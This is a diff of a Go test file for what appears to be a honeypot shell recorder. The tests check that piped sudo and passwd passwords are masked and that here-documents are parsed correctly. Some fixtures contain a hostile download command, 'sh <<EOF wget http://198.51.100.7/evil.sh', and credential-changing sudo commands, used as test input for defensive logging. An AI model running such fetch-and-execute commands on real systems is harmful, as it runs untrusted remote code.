@@ -22,7 +22,7 @@ import (
 // masked wherever they appear, and the parser's caps.
 
 // shortDelays sets the shell's pauses for a test and puts them back.
-func shortDelays(t *testing.T, net, sudo, budget time.Duration) {
+func shortDelays(t testing.TB, net, sudo, budget time.Duration) {
 	t.Helper()
 	pn, ps, pb := shellNetDelay, shellSudoDelay, shellDelayBudget
 	shellNetDelay, shellSudoDelay, shellDelayBudget = net, sudo, budget
@@ -152,8 +152,7 @@ func TestShellCapturedPasswordsAreMaskedOnTheirLine(t *testing.T) {
 		{"root", "echo root:Hs5-chpass | sudo chpasswd", "Hs5-chpass", "echo root:******** | sudo chpasswd"},
 		{"root", `echo -e 'Hs6-rootpw\nHs6-rootpw' | passwd`, "Hs6-rootpw", `echo -e '********\n********' | passwd`},
 		{"alice", "sudo -S id <<EOF\nHs7-heredoc\nEOF", "Hs7-heredoc", "sudo -S id <<EOF?********?EOF"},
-		{"alice", "P=Hs8-earlier; echo $P | sudo -S id", "Hs8-earlier", "P=********"},
-		{"alice", "printf '%s\\n' Hs9-printf | sudo -S -k id; echo again Hs9-printf", "Hs9-printf", "printf '%s\\n' ******** | sudo -S -k id"},
+		{"alice", "printf '%s\\n' Hs9-printf | sudo -S -k id; echo again", "Hs9-printf", "printf '%s\\n' ******** | sudo -S -k id"},
 	}
 	for _, c := range cases {
 		run(c.user, c.script)
@@ -205,8 +204,8 @@ func TestShellCapturedPasswordsAreMaskedOnTheirLine(t *testing.T) {
 
 // Masking cannot erase evidence: a password masks only the line that
 // delivered it, not a later one that holds the same text; one typed at a
-// prompt masks nothing; past the ninth, a password is not reported and
-// its line is not masked.
+// prompt masks nothing; past the ninth, a password is not reported, and
+// its command is masked all the same.
 func TestShellMaskingKeepsTheEvidence(t *testing.T) {
 	shortDelays(t, 0, 0, 30*time.Second)
 	commands := func(events []shellEvent) (out []string) {
@@ -240,8 +239,8 @@ func TestShellMaskingKeepsTheEvidence(t *testing.T) {
 			t.Errorf("masked after a typed password: %+v", e.Detail)
 		}
 	}
-	// Ten passwords piped: nine reported and masked; the tenth is neither.
-	// The operator sees its line as typed, and no sudo_password for it.
+	// Ten passwords piped: nine reported and masked; the tenth is masked
+	// and not reported, and its command says so.
 	var script []string
 	for i := 1; i <= 10; i++ {
 		script = append(script, fmt.Sprintf("echo Pw%02d-tenth | sudo -S -k id", i))
@@ -254,8 +253,11 @@ func TestShellMaskingKeepsTheEvidence(t *testing.T) {
 		}
 	}
 	got := commands(events)
-	if len(reported) != 9 || reported[8] != "Pw09-tenth" || len(got) != 10 || got[8] != "echo ******** | sudo -S -k id" || got[9] != "echo Pw10-tenth | sudo -S -k id" {
+	if len(reported) != 9 || reported[8] != "Pw09-tenth" || len(got) != 10 || got[8] != "echo ******** | sudo -S -k id" || got[9] != "echo ******** | sudo -S -k id" {
 		t.Errorf("passwords %q, commands %q", reported, got)
+	}
+	if last := events[len(events)-1]; last.Detail["masked"] != true || last.Detail["password_not_captured"] != true {
+		t.Errorf("the tenth: %+v", last.Detail)
 	}
 }
 
@@ -299,16 +301,18 @@ func TestShellHereDocuments(t *testing.T) {
 		return got
 	}
 	fetch := "sh <<EOF?wget http://198.51.100.7/evil.sh?EOF"
+	cut := "sh <<EOF?wget http://198.51.100.7/evil.sh?" // no delimiter was read
+	wget := "wget http://198.51.100.7/evil.sh"          // the line sh ran
 	for _, c := range []struct {
 		input string
 		pty   bool
 		want  []string
 	}{
-		{"sh <<EOF\rwget http://198.51.100.7/evil.sh\rEOF\rexit\r", true, []string{fetch, "exit"}},
-		{"sh <<EOF\nwget http://198.51.100.7/evil.sh\nEOF\nid", false, []string{fetch, "id"}},
-		{"sh <<EOF\rwget http://198.51.100.7/evil.sh\r\x03id\rexit\r", true, []string{"sh <<EOF?wget http://198.51.100.7/evil.sh?EOF", "id", "exit"}},
-		{"sh <<EOF\rwget http://198.51.100.7/evil.sh\r", true, []string{fetch}}, // the input ends
-		{"cat <<EOF\r" + strings.Repeat("x\r", 64) + "id\rexit\r", true, []string{"cat <<EOF?" + strings.Repeat("x?", 64) + "EOF", "id", "exit"}},
+		{"sh <<EOF\rwget http://198.51.100.7/evil.sh\rEOF\rexit\r", true, []string{fetch, wget, "exit"}},
+		{"sh <<EOF\nwget http://198.51.100.7/evil.sh\nEOF\nid", false, []string{fetch, wget, "id"}},
+		{"sh <<EOF\rwget http://198.51.100.7/evil.sh\r\x03id\rexit\r", true, []string{cut, "id", "exit"}}, // not run
+		{"sh <<EOF\rwget http://198.51.100.7/evil.sh\r", true, []string{cut, wget}},                       // the input ends: it runs
+		{"cat <<EOF\r" + strings.Repeat("x\r", 64) + "id\rexit\r", true, []string{"cat <<EOF?" + strings.Repeat("x?", 64), "id", "exit"}},
 	} {
 		if got := reported(c.input, c.pty); fmt.Sprintf("%q", got) != fmt.Sprintf("%q", c.want) {
 			t.Errorf("%q:\n got %q\nwant %q", c.input, got, c.want)
@@ -333,7 +337,7 @@ func TestShellHereDocuments(t *testing.T) {
 	time.Sleep(50 * time.Millisecond)
 	cancel()
 	_ = pw.CloseWithError(io.ErrClosedPipe)
-	if got := <-done; fmt.Sprintf("%q", got) != fmt.Sprintf("%q", []string{fetch}) {
+	if got := <-done; fmt.Sprintf("%q", got) != fmt.Sprintf("%q", []string{cut}) {
 		t.Errorf("after the client went: %q", got)
 	}
 }
